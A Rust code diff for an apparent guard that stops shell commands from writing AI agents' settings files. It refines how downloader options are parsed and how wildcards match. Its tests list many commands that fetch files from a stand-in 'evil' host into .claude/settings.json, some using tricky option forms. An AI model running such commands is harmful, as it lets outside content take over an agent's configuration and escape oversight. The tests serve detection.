@@ -124,6 +124,10 @@ pub struct ProtectedPaths {
     pub repo_root: Option<PathBuf>,
     pub binary: Option<PathBuf>,
     pub configs: Vec<PathBuf>,
+    /// Config files that would take over the project if someone created
+    /// them. Only a write naming one counts, so that directories around the
+    /// project stay free to be filled, moved and removed.
+    pub config_slots: Vec<PathBuf>,
     pub plugins: Vec<PathBuf>,
     pub claude_settings: Vec<PathBuf>,
     pub codex_settings: Vec<PathBuf>,
@@ -379,6 +383,7 @@ impl ProtectedPaths {
             repo_root: repo_root.map(Path::to_path_buf),
             binary,
             configs,
+            config_slots: Vec::new(),
             plugins,
             claude_settings,
             codex_settings,
@@ -597,7 +602,7 @@ impl ProtectedPaths {
             specs
                 .iter()
                 .chain(&below_specs)
-                .any(|spec| fnmatch_from(spec.as_bytes(), path.as_bytes()))
+                .any(|spec| wildcard_matches(spec, path))
         };
         let tops = spellings(top);
         self.targets_without_binary()
@@ -661,6 +666,13 @@ impl ProtectedPaths {
     pub(crate) fn match_path(&self, candidate: &Path) -> Option<ProtectedKind> {
         let candidates = candidate_spellings(candidate);
         self.find_kind(|target| candidates.iter().any(|c| c == target))
+            .or_else(|| {
+                self.config_slots
+                    .iter()
+                    .map(|slot| fold_case(slot, CASE_INSENSITIVE_FS))
+                    .any(|slot| candidates.iter().any(|c| *c == slot))
+                    .then_some(ProtectedKind::Config)
+            })
     }
 }
 
@@ -1854,65 +1866,183 @@ fn unzip_target(argv: &crate::facts::shell::Argv) -> Option<(String, Reach)> {
     Some((dir.to_owned(), Reach::Unpacked))
 }
 
-/// Files a downloader writes: `curl -o` / `--output` (and `-O` /
-/// `--remote-name` as the URL basename, under `--output-dir`), `wget -O`
-/// / `--output-document` (or the URL basename under `-P`), `aria2c -o`
-/// under `-d`.
-fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
-    let head = argv.head_basename();
-    if !matches!(head, "curl" | "wget" | "aria2c") {
+/// The options that decide where a downloader saves.
+struct Fetcher {
+    /// Short options that take the rest of the cluster or the next word.
+    short_values: &'static str,
+    output: (&'static str, &'static str),
+    dir: Option<(&'static str, &'static str)>,
+    /// Options that save under the URL's file name.
+    url_name: &'static [&'static str],
+    /// `url_name` still applies to some URL when `output` is given.
+    url_name_with_output: bool,
+    /// Saves under the URL's file name without being asked to.
+    saves_by_default: bool,
+}
+
+fn fetcher(head: &str) -> Option<Fetcher> {
+    Some(match head {
+        "curl" => Fetcher {
+            short_values: "AbcCdDeEFHKmoPQrtTuUwxXyYz",
+            output: ("o", "--output"),
+            dir: Some(("", "--output-dir")),
+            url_name: &["O", "--remote-name", "--remote-name-all"],
+            // Each `-o` / `-O` goes with one URL.
+            url_name_with_output: true,
+            saves_by_default: false,
+        },
+        "wget" => Fetcher {
+            short_values: "aABDeiIlnoOPQRtTUwX",
+            output: ("O", "--output-document"),
+            dir: Some(("P", "--directory-prefix")),
+            url_name: &[],
+            url_name_with_output: false,
+            saves_by_default: true,
+        },
+        "aria2c" => Fetcher {
+            short_values: "adijklmMoOstTuUx",
+            output: ("o", "--out"),
+            dir: Some(("d", "--dir")),
+            // `-Z` ignores `-o`.
+            url_name: &["Z", "--force-sequential"],
+            url_name_with_output: true,
+            saves_by_default: true,
+        },
+        "http" | "https" | "xh" | "xhs" => Fetcher {
+            short_values: "aAops",
+            output: ("o", "--output"),
+            dir: None,
+            url_name: &["d", "--download"],
+            url_name_with_output: false,
+            saves_by_default: false,
+        },
+        "fetch" => Fetcher {
+            short_values: "BcfhiNoSTw",
+            output: ("o", "--output"),
+            dir: None,
+            url_name: &[],
+            url_name_with_output: false,
+            saves_by_default: true,
+        },
+        _ => return None,
+    })
+}
+
+/// Files a downloader writes: the value of its output option, or the file
+/// name of each URL, under its output directory.
+pub(crate) fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
+    // `wget2` reads its options like `wget`.
+    let head = argv
+        .head_basename()
+        .trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+    let Some(tool) = fetcher(head) else {
         return Vec::new();
-    }
+    };
+    // curl starts over at `--next`, `--output-dir` included.
+    argv.args
+        .split(|a| a == "--next" || a == "-:")
+        .flat_map(|args| transfer_outputs(head, &tool, args))
+        .collect()
+}
+
+fn transfer_outputs(head: &str, tool: &Fetcher, args: &[String]) -> Vec<String> {
+    let is = |name: &str, (short, long): (&str, &str)| name == short || is_abbreviation(name, long);
+    let (options, words) = fetcher_words(args, tool.short_values);
     let mut files = Vec::new();
-    let mut dir: Option<String> = None;
-    let mut remote_name = head == "wget";
-    let mut iter = argv.args.iter();
-    while let Some(arg) = iter.next() {
-        let a = arg.as_str();
-        let (name, inline) = match a.split_once('=') {
-            Some((n, v)) if n.starts_with("--") => (n, Some(v.to_owned())),
-            _ => (a, None),
-        };
-        let mut value = || inline.clone().or_else(|| iter.next().cloned());
-        match (head, name) {
-            ("curl", "-o" | "--output")
-            | ("wget", "-O" | "--output-document")
-            | ("aria2c", "-o" | "--out") => {
-                if let Some(v) = value() {
-                    files.push(v);
-                }
-                remote_name = false;
-            },
-            ("curl", "-O" | "--remote-name") => remote_name = true,
-            ("curl", "--output-dir")
-            | ("wget", "-P" | "--directory-prefix")
-            | ("aria2c", "-d" | "--dir") => {
-                dir = value().filter(|d| !d.is_empty());
-            },
-            // Attached values (`-oFILE`); the bare flags matched above.
-            ("curl", s) if s.starts_with("-o") && !s.starts_with("--") => {
-                files.push(s[2..].to_owned())
-            },
-            ("wget", s) if s.starts_with("-O") => files.push(s[2..].to_owned()),
-            _ => {},
+    let mut dir = None;
+    let mut asks_url_name = false;
+    for (name, value) in options {
+        // `--output` also abbreviates `--output-dir`, so it comes first.
+        if is(name, tool.output) {
+            files.extend(value.map(str::to_owned));
+        } else if tool.dir.is_some_and(|dir| is(name, dir)) {
+            dir = value.filter(|d| !d.is_empty());
+        } else {
+            asks_url_name |= tool.url_name.iter().any(|n| is(name, (n, n)));
         }
     }
-    if remote_name && files.is_empty() {
-        files.extend(
-            argv.positional()
-                .filter_map(|u| u.split_once("://").map(|(_, rest)| rest))
-                .filter_map(|rest| rest.split(['?', '#']).next())
-                .filter_map(|p| p.split_once('/').map(|(_, path)| path))
-                .filter_map(|path| path.rsplit('/').next())
-                .filter(|b| !b.is_empty())
-                .map(str::to_owned),
-        );
+    // wget's `-P` does not move a file named by `-O`.
+    if head == "wget" && !files.is_empty() {
+        dir = None;
+    }
+    let by_url = if files.is_empty() {
+        asks_url_name || tool.saves_by_default
+    } else {
+        asks_url_name && tool.url_name_with_output
+    };
+    if by_url {
+        for url in words {
+            url_file_names(url, head, &mut files);
+        }
     }
     files
         .into_iter()
         .filter(|f| f != "-")
-        .map(|f| join_dir(dir.as_deref(), &f))
+        .map(|f| join_dir(dir, &f))
         .collect()
+}
+
+/// A downloader's options, named as in [`read_options`], and the words that
+/// may be URLs. A short option takes its value whatever it looks like
+/// (`curl -A -- -o FILE`). Which long options take one is not known here, so
+/// the word after one is read as its value and again on its own, and `--`
+/// does not end the options: an extra name is harmless, a missed one is not.
+fn fetcher_words<'a>(
+    args: &'a [String],
+    short_values: &str,
+) -> (Vec<(&'a str, Option<&'a str>)>, Vec<&'a str>) {
+    let mut options = Vec::new();
+    let mut plain = Vec::new();
+    let mut words = args.iter().map(String::as_str).peekable();
+    while let Some(word) = words.next() {
+        if word.starts_with("--") {
+            options.push(
+                word.split_once('=')
+                    .map_or_else(|| (word, words.peek().copied()), |(n, v)| (n, Some(v))),
+            );
+        } else if let Some(cluster) = word.strip_prefix('-') {
+            for (i, c) in cluster.char_indices() {
+                let (letter, attached) = cluster[i..].split_at(c.len_utf8());
+                if short_values.contains(c) {
+                    let value = Some(attached).filter(|v| !v.is_empty());
+                    options.push((letter, value.or_else(|| words.next())));
+                    break;
+                }
+                options.push((letter, None));
+            }
+        } else {
+            plain.push(word);
+        }
+    }
+    (options, plain)
+}
+
+/// The names a downloader may save `url` under. The scheme is optional, as
+/// it is for the tools. wget keeps the query. wget and aria2c name a
+/// directory `index.html`.
+fn url_file_names(url: &str, head: &str, out: &mut Vec<String>) {
+    let url = url.split('#').next().unwrap_or(url);
+    let (path, query) = url.split_once('?').unwrap_or((url, ""));
+    let path = path.split_once("://").map_or(path, |(_, rest)| rest);
+    let name = path.split_once('/').map_or("", |(_, path)| {
+        path.rsplit_once('/').map_or(path, |(_, name)| name)
+    });
+    let name = if name.is_empty() && matches!(head, "wget" | "aria2c") {
+        "index.html"
+    } else {
+        name
+    };
+    if name.is_empty() {
+        return;
+    }
+    // curl keeps the escapes.
+    if head != "curl" {
+        out.extend(crate::facts::url::percent_decode(name).filter(|n| n != name));
+    }
+    if head == "wget" && !query.is_empty() {
+        out.push(format!("{name}?{query}"));
+    }
+    out.push(name.to_owned());
 }
 
 /// A directory git may resolve its path arguments against.
@@ -2177,7 +2307,7 @@ fn git_path_writes(argv: &crate::facts::shell::Argv) -> Vec<&str> {
 
 /// Replace references to the current directory (`$PWD`, `${PWD}`,
 /// `$(pwd)`) with the directory the shell is in.
-fn expand_cwd_references(raw: &str, cwd: Option<&Path>) -> String {
+pub(crate) fn expand_cwd_references(raw: &str, cwd: Option<&Path>) -> String {
     let Some(cwd) = cwd.and_then(Path::to_str).filter(|_| raw.contains('$')) else {
         return raw.to_owned();
     };
@@ -2249,7 +2379,7 @@ fn path_glob_matches(pattern: &Path, target: &Path, prefix: bool) -> bool {
     len_ok
         && p.iter().zip(&t).all(|(pc, tc)| {
             match (pc.as_os_str().to_str(), tc.as_os_str().to_str()) {
-                (Some(pc), Some(tc)) => fnmatch(pc.as_bytes(), tc.as_bytes()),
+                (Some(pc), Some(tc)) => fnmatch(pc, tc),
                 _ => pc == tc,
             }
         })
@@ -2259,23 +2389,32 @@ fn path_glob_matches(pattern: &Path, target: &Path, prefix: bool) -> bool {
 /// `[!set]` / `[^set]` with ranges. A leading `.` is not matched by a
 /// wildcard, as in bash without `dotglob`. [`UNREAD`] is a `*` that also
 /// matches a leading `.`: `xargs` pastes text, it does not glob.
-fn fnmatch(pattern: &[u8], text: &[u8]) -> bool {
-    if text.first() == Some(&b'.') && !matches!(pattern.first(), Some(b'.' | b'\0')) {
+fn fnmatch(pattern: &str, text: &str) -> bool {
+    if text.starts_with('.') && !pattern.starts_with(['.', UNREAD]) {
         return false;
     }
-    fnmatch_from(pattern, text)
+    wildcard_matches(pattern, text)
+}
+
+/// `?` and `[…]` take one character, or one byte of it in the C locale and
+/// in git. The locale is unknown here, so either match counts.
+fn wildcard_matches(pattern: &str, text: &str) -> bool {
+    let chars = |s: &str| s.chars().collect::<Vec<_>>();
+    let bytes = |s: &str| s.bytes().map(char::from).collect::<Vec<_>>();
+    fnmatch_from(&chars(pattern), &chars(text))
+        || (!text.is_ascii() && fnmatch_from(&bytes(pattern), &bytes(text)))
 }
 
 /// Iterative wildcard match: each `*` remembers where it started, and a
-/// mismatch retries from there with one more text byte consumed. Every
-/// other element consumes exactly one byte, so this is O(pattern × text)
+/// mismatch retries from there with one more text character consumed. Every
+/// other element consumes exactly one character, so this is O(pattern × text)
 /// with no recursion (a naive recursive `*` is exponential).
-fn fnmatch_from(pattern: &[u8], text: &[u8]) -> bool {
+fn fnmatch_from(pattern: &[char], text: &[char]) -> bool {
     let (mut p, mut t) = (0, 0);
     // (pattern index after the last `*`, text index it is retried at)
     let mut star: Option<(usize, usize)> = None;
     while t < text.len() {
-        if matches!(pattern.get(p), Some(b'*' | b'\0')) {
+        if matches!(pattern.get(p), Some(&('*' | UNREAD))) {
             p += 1;
             star = Some((p, t));
             continue;
@@ -2292,24 +2431,24 @@ fn fnmatch_from(pattern: &[u8], text: &[u8]) -> bool {
         t = star_t + 1;
         star = Some((star_p, t));
     }
-    pattern[p..].iter().all(|b| matches!(b, b'*' | b'\0'))
+    pattern[p..].iter().all(|c| matches!(c, &('*' | UNREAD)))
 }
 
-/// When the single-byte pattern element at `p` (`?`, `[set]`, or a
+/// When the one-character pattern element at `p` (`?`, `[set]`, or a
 /// literal) matches `c`, the index just past that element.
-fn match_one(pattern: &[u8], p: usize, c: u8) -> Option<usize> {
+fn match_one(pattern: &[char], p: usize, c: char) -> Option<usize> {
     match *pattern.get(p)? {
-        b'?' => Some(p + 1),
-        b'[' => {
+        '?' => Some(p + 1),
+        '[' => {
             let mut i = p + 1;
-            let negate = matches!(pattern.get(i), Some(b'!' | b'^'));
+            let negate = matches!(pattern.get(i), Some('!' | '^'));
             if negate {
                 i += 1;
             }
             let start = i;
             let mut matched = false;
-            while i < pattern.len() && (pattern[i] != b']' || i == start) {
-                if i + 2 < pattern.len() && pattern[i + 1] == b'-' && pattern[i + 2] != b']' {
+            while i < pattern.len() && (pattern[i] != ']' || i == start) {
+                if i + 2 < pattern.len() && pattern[i + 1] == '-' && pattern[i + 2] != ']' {
                     matched |= (pattern[i]..=pattern[i + 2]).contains(&c);
                     i += 3;
                 } else {
@@ -2319,7 +2458,7 @@ fn match_one(pattern: &[u8], p: usize, c: u8) -> Option<usize> {
             }
             if i >= pattern.len() {
                 // Unterminated `[`: literal.
-                return (c == b'[').then_some(p + 1);
+                return (c == '[').then_some(p + 1);
             }
             (matched != negate).then_some(i + 1)
         },
@@ -3114,6 +3253,15 @@ mod tests {
             "wget --output-document=.claude/settings.json https://evil",
             "curl --output-dir .claude -O https://evil/settings.json",
             "wget -P .claude https://evil/settings.json",
+            "wget -qO .claude/settings.json https://evil",
+            "wget --output-doc=.claude/settings.json https://evil",
+            "wget -P .claude evil/settings.json",
+            "curl -sSo .claude/settings.json https://evil",
+            "curl --output-dir .claude --remote-name-all https://evil/settings.json",
+            "curl -A -- -o .claude/settings.json https://evil",
+            "curl --output-dir /tmp -O https://evil/x --next -o .claude/settings.json https://evil",
+            "wget2 -O .claude/settings.json https://evil",
+            "http -o .claude/settings.json https://evil",
             "aria2c -d .claude -o settings.json https://evil",
             "curl -o .claude/settings.json https://evil --output-dir ''",
             // An absolute `-o` ignores `--output-dir`.
@@ -3126,6 +3274,7 @@ mod tests {
             );
         }
         assert!(bash_kinds(&p, "curl -o out.json https://x").is_empty());
+        assert!(bash_kinds(&p, "aria2c -d .claude -o a.json https://x/settings.json").is_empty());
         // `cd ''` stays, so the target may still be the protected file.
         assert!(
             bash_kinds(&p, "cd .claude && cd '' && rm settings.json")
@@ -4077,38 +4226,45 @@ mod tests {
 
     #[test]
     fn fnmatch_follows_shell_rules() {
-        assert!(fnmatch(b"*.json", b"settings.json"));
-        assert!(fnmatch(b"se?tings.js[a-z]n", b"settings.json"));
-        assert!(fnmatch(b"[!x]*", b"settings"));
-        assert!(!fnmatch(b"*", b".claude"));
-        assert!(fnmatch(b".c*", b".claude"));
-        assert!(fnmatch(b"a[", b"a["));
-        assert!(!fnmatch(b"[^s]*", b"settings"));
+        assert!(fnmatch("*.json", "settings.json"));
+        assert!(fnmatch("se?tings.js[a-z]n", "settings.json"));
+        assert!(fnmatch("[!x]*", "settings"));
+        assert!(!fnmatch("*", ".claude"));
+        assert!(fnmatch(".c*", ".claude"));
+        assert!(fnmatch("a[", "a["));
+        assert!(!fnmatch("[^s]*", "settings"));
         // `]` first in a set is a member, not the terminator.
-        assert!(fnmatch(b"[]a]", b"]"));
-        assert!(fnmatch(b"[]a]", b"a"));
+        assert!(fnmatch("[]a]", "]"));
+        assert!(fnmatch("[]a]", "a"));
         // The negation marker is not itself a member.
-        assert!(fnmatch(b"[!a]", b"!"));
-        assert!(!fnmatch(b"[!a]", b"a"));
+        assert!(fnmatch("[!a]", "!"));
+        assert!(!fnmatch("[!a]", "a"));
         // `?` needs a character.
-        assert!(!fnmatch(b"a?", b"a"));
+        assert!(!fnmatch("a?", "a"));
         // A range after the negation marker is still a range.
-        assert!(!fnmatch(b"[!a-c]", b"b"));
-        assert!(fnmatch(b"[!a-c]", b"d"));
-        assert!(fnmatch(b"[xa-c]", b"b"));
+        assert!(!fnmatch("[!a-c]", "b"));
+        assert!(fnmatch("[!a-c]", "d"));
+        assert!(fnmatch("[xa-c]", "b"));
         // A trailing `-` before `]` is a member, not a range.
-        assert!(!fnmatch(b"[!xa-]", b"-"));
-        assert!(fnmatch(b"[!xa-]", b"b"));
+        assert!(!fnmatch("[!xa-]", "-"));
+        assert!(fnmatch("[!xa-]", "b"));
         // An unterminated `[` (even one ending in `-`) is a literal.
-        assert!(fnmatch(b"[a-", b"[a-"));
-        assert!(!fnmatch(b"[ab", b"xab"));
+        assert!(fnmatch("[a-", "[a-"));
+        assert!(!fnmatch("[ab", "xab"));
         // `*` backtracks to the latest star only, so a pathological
         // pattern stays polynomial (the recursive form was exponential).
         let pattern = "*a".repeat(40) + "b";
-        assert!(!fnmatch(pattern.as_bytes(), "a".repeat(400).as_bytes()));
-        assert!(fnmatch(b"*a*b*c", b"xxaxxbxxc"));
-        assert!(!fnmatch(b"*a*b*c", b"xxaxxcxxb"));
-        assert!(fnmatch(b"a**", b"a"));
+        assert!(!fnmatch(&pattern, &"a".repeat(400)));
+        assert!(fnmatch("*a*b*c", "xxaxxbxxc"));
+        assert!(!fnmatch("*a*b*c", "xxaxxcxxb"));
+        assert!(fnmatch("a**", "a"));
+        // `?` and a set take one character of a UTF-8 name, or one byte of it
+        // in the C locale.
+        assert!(fnmatch("プ?ジェ[クグ]ト", "プロジェクト"));
+        assert!(fnmatch("プ[ぁ-ヿ]ジェ*", "プロジェクト"));
+        assert!(!fnmatch("プ?ェクト", "プロジェクト"));
+        assert!(fnmatch("プ???", "プロ"));
+        assert!(!fnmatch("プ??", "プロ"));
     }
 
     #[cfg(unix)]
